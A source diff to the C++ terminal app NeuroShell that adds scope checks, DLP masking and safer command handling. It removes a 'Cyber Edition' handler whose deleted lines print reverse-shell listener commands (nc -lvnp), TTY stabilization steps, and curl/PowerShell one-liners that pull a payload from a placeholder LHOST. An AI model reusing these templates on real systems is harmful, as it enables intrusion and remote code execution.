-            int idx = std::stoi(target);
-            if (idx >= 1 && idx <= (int)g_cached_repos.size()) {
-                std::string repoSlug = g_cached_repos[idx - 1].name;
-                std::string url = "https://github.com/" + repoSlug;
-                std::cout << "\n  " << C_GREEN << "🌐 Opening GitHub Repository: " << C_BOLD << C_WHITE << url << C_RESET << "\n\n";
+        if (!target.empty() && std::all_of(target.begin(), target.end(),
+                                           [](unsigned char c) { return std::isdigit(c) != 0; })) {
+            try {
+                int idx = std::stoi(target);
+                if (idx >= 1 && idx <= (int)g_cached_repos.size()) {
+                    std::string repoSlug = g_cached_repos[idx - 1].name;
+                    std::string url = "https://github.com/" + repoSlug;
+                    std::cout << "\n  " << C_GREEN << "🌐 Opening GitHub Repository: " << C_BOLD << C_WHITE << url << C_RESET << "\n\n";
 #if defined(_WIN32)
-                ShellExecuteA(NULL, "open", url.c_str(), NULL, NULL, SW_SHOWNORMAL);
+                    ShellExecuteA(NULL, "open", url.c_str(), NULL, NULL, SW_SHOWNORMAL);
 #elif defined(__APPLE__)
-                neuroshell::safe_exec::RunStatus({"open", url});
+                    neuroshell::safe_exec::RunStatus({"open", url});
 #else
-                neuroshell::safe_exec::RunStatus({"xdg-open", url});
+                    neuroshell::safe_exec::RunStatus({"xdg-open", url});
 #endif
-                return;
+                    return;
+                }
+            } catch (const std::exception&) {
+                // Out-of-range integer — fall through to normal resolution.
             }
         }
 
-        // 3. GitHub repository slug (e.g. "open abneeshsingh21/neuroshell")
+        // 3. GitHub repository slug (e.g. "open ASWorks-Studios/neuroshell")
         if (target.find('/') != std::string::npos && target.rfind("http", 0) != 0 && neuroshell::safe_exec::IsValidRepoSlug(target)) {
             std::string url = "https://github.com/" + target;
             std::cout << "\n  " << C_GREEN << "🌐 Opening GitHub Repository: " << C_BOLD << C_WHITE << url << C_RESET << "\n\n";
@@ -4017,7 +4713,7 @@ public:
 
         // 4. URL or Web Domain (e.g. "open https://google.com" or "open google.com")
         std::string lowerTarget = target;
-        std::transform(lowerTarget.begin(), lowerTarget.end(), lowerTarget.begin(), ::tolower);
+        std::transform(lowerTarget.begin(), lowerTarget.end(), lowerTarget.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         if (lowerTarget.rfind("http://", 0) == 0 || lowerTarget.rfind("https://", 0) == 0 ||
             lowerTarget.find(".com") != std::string::npos || lowerTarget.find(".org") != std::string::npos ||
             lowerTarget.find(".io") != std::string::npos || lowerTarget.find(".net") != std::string::npos ||
@@ -4093,50 +4789,33 @@ public:
         }
 #endif
 
-        // 8. Universal Smart Open via Python IPC Engine (Dynamic App / Setting / Tool Resolution)
-        std::string pyBin = GetPythonBinary();
-        fs::path root = PlatformFS::GetNeuroShellRoot();
-        std::string rootStr = root.string();
-        for (char& c : rootStr) { if (c == '\\') c = '/'; }
-
-        std::string escapedTarget = target;
-        for (char& c : escapedTarget) { if (c == '"' || c == '\\') c = ' '; }
-
-        std::string runnerCmd = pyBin + " -c \"import sys; sys.path.insert(0, '" + rootStr + "'); from intelligence.smart_open import SmartOpenEngine; res = SmartOpenEngine().try_resolve('open " + escapedTarget + "'); print(res.command if res else '')\"";
-        PlatformProcessRunner::ExecResult smartRes = PlatformProcessRunner::Execute(runnerCmd);
-        
-        std::string resolvedCmd = smartRes.output;
-        size_t cs = resolvedCmd.find_first_not_of(" \t\r\n");
-        if (cs != std::string::npos) resolvedCmd = resolvedCmd.substr(cs);
-        else resolvedCmd = "";
-        size_t ce = resolvedCmd.find_last_not_of(" \t\r\n");
-        if (ce != std::string::npos) resolvedCmd = resolvedCmd.substr(0, ce + 1);
-
-        if (smartRes.exitCode == 0 && !resolvedCmd.empty() &&
-            resolvedCmd.find("ParserError") == std::string::npos &&
-            resolvedCmd.find("Unexpected token") == std::string::npos &&
-            resolvedCmd.find("Traceback") == std::string::npos &&
-            resolvedCmd.find("Error") == std::string::npos) {
-            std::cout << "\n  " << C_GREEN << "🚀 Launching: " << C_BOLD << C_WHITE << target << C_RESET << " (" << C_MUTED << resolvedCmd << C_RESET << ")\n\n";
-            PlatformProcessRunner::Execute(resolvedCmd);
-            return;
+        // Use the same assessed translation, blast-radius, scope, and DLP contract as
+        // other natural-language commands. Target text remains RPC data.
+        std::string shell;
+        auto command = TranslateNaturalLanguage("open " + target, shell);
+        if (!command.empty()) {
+            if (!BlastRadiusGate(command)) {
+                std::cout << "  " << C_YELLOW << "◼ Open command aborted — nothing was executed." << C_RESET << "\n\n";
+                return;
+            }
+            std::string scopeReason;
+            if (!ValidateCommandScope(command, scopeReason)) {
+                std::cout << "\n  " << C_RED << "Command blocked: " << scopeReason << C_RESET << "\n";
+                return;
+            }
+            auto result = PlatformProcessRunner::Execute(
+                command,
+                [this](const std::string& line) { return dlpMasker.filter_stream(line); },
+                nullptr, false, shell);
+            if (result.exitCode != 0)
+                std::cerr << "Open command failed (exit " << result.exitCode << ")\n";
+        } else {
+            std::cout << "Unable to resolve or authorize opening: " << target << "\n";
         }
-
-        // 9. Zero-Hardcoding Fallback: Launch via OS Process Manager directly
-        std::cout << "\n  " << C_GREEN << "🚀 Launching Application: " << C_BOLD << C_WHITE << cleanApp << C_RESET << "\n\n";
-#if defined(_WIN32)
-        std::string fallbackCmd = "powershell -NoProfile -Command \"Start-Process '" + cleanApp + "'\"";
-        PlatformProcessRunner::Execute(fallbackCmd);
-#elif defined(__APPLE__)
-        std::string fallbackCmd = "open -a \"" + cleanApp + "\"";
-        PlatformProcessRunner::Execute(fallbackCmd);
-#else
-        std::string fallbackCmd = "xdg-open \"" + cleanApp + "\" || gtk-launch \"" + cleanApp + "\"";
-        PlatformProcessRunner::Execute(fallbackCmd);
-#endif
     }
 
     void HandleOpenRepoCommand(const std::string& rawTarget) {
+        if (!AllowOpaqueOperation("repository tools and external applications")) return;
         HandleUniversalOpenCommand(rawTarget);
     }
 
@@ -4147,7 +4826,7 @@ public:
         else input = "";
 
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         std::string args = "";
         if (lower == "uninstall" || lower == "/uninstall") {
@@ -4167,10 +4846,7 @@ public:
         args.erase(0, args.find_first_not_of(" \t"));
         args.erase(args.find_last_not_of(" \t") + 1);
 
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "uninstaller.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+        RunPythonFeatureText("uninstall", args);
     }
 
     void HandleDeleteCommand(const std::string& rawInput) {
@@ -4180,7 +4856,7 @@ public:
         else input = "";
 
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         std::string args = "";
         if (lower == "delete" || lower == "/delete" || lower == "trash") {
@@ -4211,10 +4887,7 @@ public:
         args.erase(0, args.find_first_not_of(" \t"));
         args.erase(args.find_last_not_of(" \t") + 1);
 
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "deleter.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+        RunPythonFeatureText("delete", args);
     }
 
     void HandleRunCodeCommand(const std::string& rawInput) {
@@ -4224,7 +4897,7 @@ public:
         else input = "";
 
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         std::string args = "";
         if (lower == "run" || lower == "/run") {
@@ -4254,124 +4927,52 @@ public:
         args.erase(0, args.find_first_not_of(" \t"));
         args.erase(args.find_last_not_of(" \t") + 1);
 
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "code_runner.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+        RunPythonFeatureText("run", args);
+    }
+
+    bool HandleStatusCommand(bool refreshSession = false) {
+        std::cout << "NeuroShell v" << NEUROSHELL_VERSION << " | Local developer terminal\n";
+        std::cout << "Native help and runner usage: available (no model or daemon required)\n";
+        const auto status = ipcClient.Status(750);
+        if (!status.success || status.status != "ready") {
+            std::cout << "Daemon: " << status.status << "\n";
+            if (!status.error.empty()) std::cout << "Details: " << dlpMasker.filter_stream(status.error) << "\n";
+            std::cout << "Shared safety state: unavailable; execution remains blocked.\n"
+                      << "Use /help for local commands. Restart the app/daemon, then retry /status.\n";
+            return false;
+        }
+        if (refreshSession) {
+            auto sessionState = ipcClient.Session("", 500);
+            if (sessionState.success) {
+                ApplySession(sessionState);
+            }
+        }
+        std::cout << "Daemon: ready\nConfigured provider: " << dlpMasker.filter_stream(status.provider)
+                  << " | Model: " << dlpMasker.filter_stream(status.model) << "\n"
+                  << "Model inference readiness: not probed (diagnostics never load a model).\n"
+                  << "Shared scope and safety are checked before execution; cloud/cyber agents are retired.\n";
+        return true;
     }
 
     void HandleCyberCommand(const std::string& input) {
-        std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
-        size_t s = lower.find_first_not_of(" \t\r\n/");
-        if (s != std::string::npos) lower = lower.substr(s);
-
-        if (lower == "mode cyber" || lower == "edition cyber" || lower == "cyber") {
-            isCyberEdition = true;
-            std::cout << "\n" << C_BOLD << C_GREEN << "╭── 🛡️ NeuroShell Cyber Edition Activated ────────────────────────────╮" << C_RESET << "\n"
-                      << C_GREEN << "│ " << C_WHITE << "Mode:        Kali Security & Penetration Testing Orchestrator" << C_RESET << "\n"
-                      << C_GREEN << "│ " << C_WHITE << "Engine:      Transparent WSL2 Kali Bridge / Native POSIX PTY" << C_RESET << "\n"
-                      << C_GREEN << "│ " << C_WHITE << "Scope Guard: ACTIVE (" << activeScope << ")" << C_RESET << "\n"
-                      << C_GREEN << "│ " << C_WHITE << "Features:    Payload Crafter, Staging Hub, Reverse Listeners" << C_RESET << "\n"
-                      << C_GREEN << "╰─────────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
+        std::string command = input;
+        auto start = command.find_first_not_of(" \t");
+        if (start == std::string::npos) return;
+        command = command.substr(start);
+        if (command.front() == '/') command.erase(0, 1);
+        auto split = command.find_first_of(" \t");
+        std::string verb = command.substr(0, split);
+        std::transform(verb.begin(), verb.end(), verb.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (command == "scope" || command == "scope show" || command == "scope list" || command == "scope status") {
+            if (LoadSession()) std::cout << "Scope guard: " << FormatActiveScope() << "\n";
             return;
         }
-
-        if (lower == "mode standard" || lower == "edition standard" || lower == "standard") {
-            isCyberEdition = false;
-            std::cout << "\n" << C_BOLD << C_CYAN << "╭── ⚡ NeuroShell Standard Developer Edition Activated ───────────────╮" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_WHITE << "Mode:        Full-Stack Polyglot Developer Terminal" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_WHITE << "Languages:   Python, C++, Java, Rust, Go, TypeScript, C#, Dart" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_WHITE << "Features:    Zero-Config Code Runner, Git & GitHub Lifecycle" << C_RESET << "\n"
-                      << C_CYAN << "╰─────────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
+        if (verb == "scope" || verb == "mode" || verb == "edition") {
+            RunPythonSlash("/" + verb + (split == std::string::npos ? "" : command.substr(split)));
             return;
         }
-
-        std::string pyBin = GetPythonBinary();
-
-        if (lower.rfind("scope", 0) == 0) {
-            std::string sub = input;
-            if (sub.rfind("/", 0) == 0) sub = sub.substr(1);
-            if (lower.find("show") != std::string::npos || lower.find("status") != std::string::npos || lower == "scope") {
-                std::cout << "\n  " << C_BOLD << C_GREEN << "🛡️ Active Engagement Scope: " << C_WHITE << activeScope << C_RESET << "\n\n";
-                return;
-            }
-            if (lower.rfind("scope add ", 0) == 0 || lower.rfind("scope set ", 0) == 0) {
-                std::string target = input.substr(input.find_last_of(" \t") + 1);
-                activeScope = target;
-                std::cout << "\n  " << C_GREEN << "✔ Target authorized in scope: " << C_BOLD << C_WHITE << target << C_RESET << "\n\n";
-                return;
-            }
-        }
-
-        if (lower.rfind("payload", 0) == 0) {
-            std::string raw = input;
-            if (raw.rfind("/", 0) == 0) raw = raw.substr(1);
-            std::vector<std::string> parts;
-            std::stringstream ss(raw);
-            std::string w;
-            while (ss >> w) parts.push_back(w);
-
-            std::string lang = parts.size() > 1 ? parts[1] : "bash";
-            std::string port = parts.size() > 2 ? parts[2] : "4444";
-
-            std::string pyCode = "from editions.cyber.payloads.generator import PayloadGenerator; res = PayloadGenerator.generate('" + lang + "', lport=" + port + "); print(res.payload)";
-            std::string cmd = pyBin + " -c \"" + pyCode + "\"";
-            PlatformProcessRunner::ExecResult res = PlatformProcessRunner::Execute(cmd);
-            std::string out = res.output;
-            while (!out.empty() && (out.back() == '\r' || out.back() == '\n')) out.pop_back();
-
-            std::cout << "\n  " << C_BOLD << C_GREEN << "╭── 💣 NeuroShell Payload Crafter (" << lang << ") ────────────────╮" << C_RESET << "\n"
-                      << "  " << C_GREEN << "│ " << C_WHITE << "Connecting Back: " << C_YELLOW << "Port " << port << C_RESET << "\n"
-                      << "  " << C_GREEN << "│ " << C_BOLD << C_WHITE << "Payload One-Liner:" << C_RESET << "\n"
-                      << "  " << C_GREEN << "│ " << C_YELLOW << out << C_RESET << "\n"
-                      << "  " << C_GREEN << "╰─────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
-            return;
-        }
-
-        if (lower.rfind("stage", 0) == 0) {
-            std::string raw = input;
-            if (raw.rfind("/", 0) == 0) raw = raw.substr(1);
-            std::vector<std::string> parts;
-            std::stringstream ss(raw);
-            std::string w;
-            while (ss >> w) parts.push_back(w);
-
-            std::string file = parts.size() > 1 ? parts[1] : "payload.sh";
-            std::string port = parts.size() > 2 ? parts[2] : "8000";
-
-            std::cout << "\n  " << C_BOLD << C_CYAN << "╭── 🚀 Payload Staging Server Active ─────────────────────────────╮" << C_RESET << "\n"
-                      << "  " << C_CYAN << "│ " << C_WHITE << "Serving: " << C_YELLOW << file << C_WHITE << " on port " << port << C_RESET << "\n"
-                      << "  " << C_CYAN << "│\n"
-                      << "  " << C_CYAN << "│ " << C_BOLD << C_WHITE << "Windows Target Pull One-Liner:" << C_RESET << "\n"
-                      << "  " << C_CYAN << "│ " << C_YELLOW << "powershell -c \"irm http://<LHOST>:" << port << "/" << file << " -OutFile " << file << "\"" << C_RESET << "\n"
-                      << "  " << C_CYAN << "│\n"
-                      << "  " << C_CYAN << "│ " << C_BOLD << C_WHITE << "Linux Target Pull One-Liner:" << C_RESET << "\n"
-                      << "  " << C_CYAN << "│ " << C_YELLOW << "curl -sSL http://<LHOST>:" << port << "/" << file << " -o " << file << " && chmod +x " << file << C_RESET << "\n"
-                      << "  " << C_CYAN << "╰─────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
-            return;
-        }
-
-        if (lower.rfind("listen", 0) == 0) {
-            std::string raw = input;
-            if (raw.rfind("/", 0) == 0) raw = raw.substr(1);
-            std::vector<std::string> parts;
-            std::stringstream ss(raw);
-            std::string w;
-            while (ss >> w) parts.push_back(w);
-            std::string port = parts.size() > 1 ? parts[1] : "4444";
-
-            std::cout << "\n  " << C_BOLD << C_MAGENTA << "╭── 🎧 Reverse Shell Multi-Handler ──────────────────────────────╮" << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "│ " << C_WHITE << "Listening for incoming reverse connections on port " << C_YELLOW << port << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "│ " << C_WHITE << "Command: " << C_BOLD << C_WHITE << "nc -lvnp " << port << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "│\n"
-                      << "  " << C_MAGENTA << "│ " << C_BOLD << C_WHITE << "TTY Auto-Stabilization Guide:" << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "│ " << C_YELLOW << "1. In shell: python3 -c \"import pty; pty.spawn('/bin/bash')\"" << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "│ " << C_YELLOW << "2. Background: Ctrl + Z" << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "│ " << C_YELLOW << "3. In host:  stty raw -echo; fg; reset" << C_RESET << "\n"
-                      << "  " << C_MAGENTA << "╰────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
-            return;
-        }
+        if (verb == "standard") { RunPythonSlash("/mode standard"); return; }
+        std::cout << "Cyber automation is retired. Scope and safety still apply.\n";
     }
 
     void HandleMkCommand(const std::string& rawInput) {
@@ -4396,7 +4997,12 @@ public:
         }
 
         std::vector<std::string> targets;
-        size_t colonPos = expr.find(':');
+        const bool isWindowsDrive = expr.size() >= 3 &&
+            std::isalpha(static_cast<unsigned char>(expr[0])) &&
+            expr[1] == ':' && (expr[2] == '\\' || expr[2] == '/');
+        size_t colonPos = isWindowsDrive ? std::string::npos : expr.find(':');
+        size_t bOpen = expr.find('{');
+        size_t bClose = expr.find('}');
 
         if (colonPos != std::string::npos && expr.find("http://") == std::string::npos && expr.find("https://") == std::string::npos) {
             std::string baseDir = expr.substr(0, colonPos);
@@ -4414,9 +5020,7 @@ public:
                 }
             }
         }
-        else if (expr.find('{') != std::string::npos && expr.find('}') != std::string::npos) {
-            size_t bOpen = expr.find('{');
-            size_t bClose = expr.find('}');
+        else if (bOpen != std::string::npos && bClose != std::string::npos && bOpen < bClose) {
             std::string prefix = expr.substr(0, bOpen);
             std::string suffix = (bClose + 1 < expr.length()) ? expr.substr(bClose + 1) : "";
             std::string inner = expr.substr(bOpen + 1, bClose - bOpen - 1);
@@ -4440,6 +5044,16 @@ public:
         }
 
         if (targets.empty()) return;
+
+        // Enforce shared session scope & plan-mode guard before writing any files.
+        for (const auto& rawT : targets) {
+            auto check = ipcClient.CheckOperation("local_write", rawT);
+            if (!check.success || !check.allowed) {
+                std::cout << "\n  " << C_RED << "Scaffolding blocked: "
+                          << (check.success ? check.reason : check.error) << C_RESET << "\n\n";
+                return;
+            }
+        }
 
         int createdFiles = 0;
         int createdDirs = 0;
@@ -4493,56 +5107,44 @@ public:
 
     void HandleSlashCommand(const std::string& input) {
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        size_t s = lower.find_first_not_of(" \t\r\n");
+        if (s != std::string::npos) lower = lower.substr(s);
+        size_t e = lower.find_last_not_of(" \t\r\n");
+        if (e != std::string::npos) lower = lower.substr(0, e + 1);
 
         if (lower == "/help" || lower == "help") {
             std::cout << "\n" << C_BOLD << C_CYAN << "╭── ⌬ NeuroShell Enterprise Command Reference ─────────────────────────╮" << C_RESET << "\n"
                       << C_CYAN << "│" << C_RESET << "\n"
                       << C_CYAN << "│ " << C_BOLD << C_WHITE << " 🧠 Natural Language & AI Directives" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "<plain english>" << C_RESET << "       Translate natural language to shell command\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "<cmd> | @ai <query>" << C_RESET << "    Pipe command output to AI assistant\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "<cmd> | @fix" << C_RESET << "          Diagnose and auto-fix failing pipeline\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "@agent <goal>" << C_RESET << "         Autonomous multi-step agent planner\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "<plain english>" << C_RESET << "       Retrieve supported local shell actions\n"
                       << C_CYAN << "│\n"
-                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " 🧪 Parallel Test Orchestrator" << C_RESET << "\n"
+                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " 🛡️ Session Scope & Network Diagnostics" << C_RESET << "\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/mode / /scope" << C_RESET << "         Inspect session and scope restrictions\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "scope add <ip/cidr>" << C_RESET << "   Add target IP or subnet to authorized scope\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "scope show / reset" << C_RESET << "    View or reset authorized engagement scope\n"
+                      << C_CYAN << "│\n"
+                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " 🧪 Parallel Test & Task Supervisor" << C_RESET << "\n"
                       << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "test" << C_RESET << "                  Run parallel test suite across all CPU cores\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "test changed" << C_RESET << "          Run tests only for modified git files\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "test <python|node|rust>" << C_RESET << " Run language-specific test suite in polyglot repo\n"
-                      << C_CYAN << "│\n"
-                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " 🚀 Multi-Process Task Supervisor" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "start <svc1> and <svc2>" << C_RESET << " Run multiple services concurrently in parallel\n"
                       << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "tasks" << C_RESET << "                 View dashboard of running background workers\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "stop <name|id>" << C_RESET << "        Stop individual background service\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "restart <name|id>" << C_RESET << "     Restart individual background service\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "stop all" << C_RESET << "              Terminate all background processes (0 zombies)\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "stop <name|all>" << C_RESET << "       Stop individual or all background services\n"
                       << C_CYAN << "│\n"
                       << C_CYAN << "│ " << C_BOLD << C_WHITE << " ⚡ Navigation & Everyday Shortcuts" << C_RESET << "\n"
                       << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "z <directory>" << C_RESET << "         Fuzzy jump to any directory\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << ".. / ... / ...." << C_RESET << "       Jump 1, 2, or 3 folder levels up\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "cd -" << C_RESET << "                 Return to previous directory\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "undo" << C_RESET << "                 Restore files from last destructive command\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "undo list" << C_RESET << "            Show available undo snapshots\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/sandbox" << C_RESET << "             Kernel sandbox status / off|project|strict\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "!<cmd>" << C_RESET << "               Run one command outside the kernel sandbox\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "ports" << C_RESET << "                Show active listening TCP ports\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "wifi" << C_RESET << "                 Show saved Wi-Fi networks & passwords\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "specs" << C_RESET << "                Show CPU, RAM, and hardware telemetry\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << ".. / ... / cd -" << C_RESET << "       Jump up levels or return to previous folder\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "undo / undo list" << C_RESET << "      Restore files from last destructive command\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "ports / wifi / specs" << C_RESET << "  Inspect listening ports, Wi-Fi & hardware\n"
                       << C_CYAN << "│\n"
-                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " 🪟 Panes, Tabs & Hotkeys" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "vsplit / hsplit" << C_RESET << "      Split window vertically or horizontally\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "@cluster <cmd>" << C_RESET << "        Broadcast command across all open panes\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "[F1] / [Ctrl+P]" << C_RESET << "       Open in-terminal Command Palette\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "[Ctrl+R]" << C_RESET << "              Fuzzy interactive history search\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "[Ctrl+T] / [Ctrl+W]" << C_RESET << "   Create / Close terminal tab\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "[Ctrl+U]" << C_RESET << "              Toggle DLP sensitive data unmasking\n"
-                      << C_CYAN << "│\n"
-                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " ⚙️ Configuration & Security" << C_RESET << "\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/api-key" << C_RESET << "             Configure AI providers (Groq, OpenAI, Ollama...)\n"
+                      << C_CYAN << "│ " << C_BOLD << C_WHITE << " ⚙️ Configuration & Telemetry" << C_RESET << "\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/status" << C_RESET << "               View bounded, read-only daemon diagnostics\n"
+                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/api-key" << C_RESET << "             Retired: local model needs no API key\n"
                       << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/model" << C_RESET << "               Switch active AI language model\n"
                       << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/theme" << C_RESET << "               Select terminal color theme\n"
-                      << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/update" << C_RESET << "              Check and install latest updates in-place\n"
                       << C_CYAN << "│ " << C_RESET << "   • " << C_YELLOW << "/dlp" << C_RESET << "                 View DLP secret masking status\n"
                       << C_CYAN << "╰─────────────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
+        }
+        else if (lower == "/status" || lower == "/doctor" || lower == "/health") {
+            HandleStatusCommand(true);
         }
         else if (lower == "/api-key") {
             HandleSlashApiKey();
@@ -4582,13 +5184,28 @@ public:
                  lower == "/cyber" || lower.rfind("/cyber ", 0) == 0 ||
                  lower == "/standard" || lower.rfind("/standard ", 0) == 0 ||
                  lower == "/scope" || lower.rfind("/scope ", 0) == 0 ||
+                 lower == "/tools" || lower == "/toolchain" ||
+                 lower == "/target" || lower == "/targets" || lower.rfind("/target ", 0) == 0 ||
+                 lower == "/report" || lower.rfind("/report ", 0) == 0 ||
+                 lower == "/rag" || lower.rfind("/rag ", 0) == 0 ||
                  lower == "/payload" || lower.rfind("/payload ", 0) == 0 ||
                  lower == "/stage" || lower.rfind("/stage ", 0) == 0 ||
                  lower == "/listen" || lower.rfind("/listen ", 0) == 0) {
             HandleCyberCommand(input);
         }
         else {
-            std::cout << C_MUTED << "  ℹ️ Executed slash command: " << input << C_RESET << "\n\n";
+            if (ipcClient.EnsureConnected() || NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipcClient, 15)) {
+                auto result = ipcClient.ExecuteSlash(input, NeuroShell::Python::Utf8(fs::current_path()));
+                if (!result.output.empty()) std::cout << result.output << "\n";
+                if (!result.success) {
+                    std::cerr << result.error << "\n";
+                    return;
+                }
+                if (result.handled) {
+                    return;
+                }
+            }
+            std::cout << "  " << C_YELLOW << "⚠ Unrecognized slash command: " << C_WHITE << input << C_MUTED << " (Type /help for available commands)" << C_RESET << "\n\n";
         }
     }
 
@@ -4596,10 +5213,79 @@ public:
     // Non-Blocking Asynchronous Process Executor
     // ═══════════════════════════════════════════════════════
 
-    void ExecuteCommand(const std::string& input, bool isInteractive = true) {
-        if (input.empty()) return;
+    void ExecuteCommand(const std::string& rawInput, bool isInteractive = true) {
+        auto start = rawInput.find_first_not_of(" \t\r\n");
+        if (start == std::string::npos) return;
+        std::string input = rawInput.substr(start, rawInput.find_last_not_of(" \t\r\n") - start + 1);
+        auto navigation = NavigationShortcut(input);
+        if (!navigation.empty()) input = navigation;
+        if (IsLocalShortcut(input)) {
+            auto split = input.find_first_of(" \t");
+            std::string verb = input.substr(0, split);
+            std::transform(verb.begin(), verb.end(), verb.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+            auto args = split == std::string::npos ? std::string::npos : input.find_first_not_of(" \t", split);
+            input = verb + (args == std::string::npos ? "" : " " + input.substr(args));
+        }
+        if (input == "/" || input == "/?") input = "/help";
+
+        if (input == "exit" || input == "quit" || input == "q") {
+            shouldExit = true;
+            return;
+        }
+        if (IsRetiredPythonPlugin(input)) {
+            std::cout << "Legacy Python plugins are retired. No plugin was loaded or trust record changed.\n";
+            return;
+        }
+        if (IsRetiredSchedule(input)) {
+            std::cout << "Natural-language scheduling is retired. No task was installed or changed.\n";
+            return;
+        }
+        if (IsRetiredAuxiliaryAPI(input)) {
+            std::cout << "The auxiliary HTTP API is retired. No server was started or changed.\n";
+            return;
+        }
+        std::string retiredVerb = input.substr(0, input.find_first_of(" \t"));
+        std::transform(retiredVerb.begin(), retiredVerb.end(), retiredVerb.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (!retiredVerb.empty() && retiredVerb[0] == '/') retiredVerb.erase(0, 1);
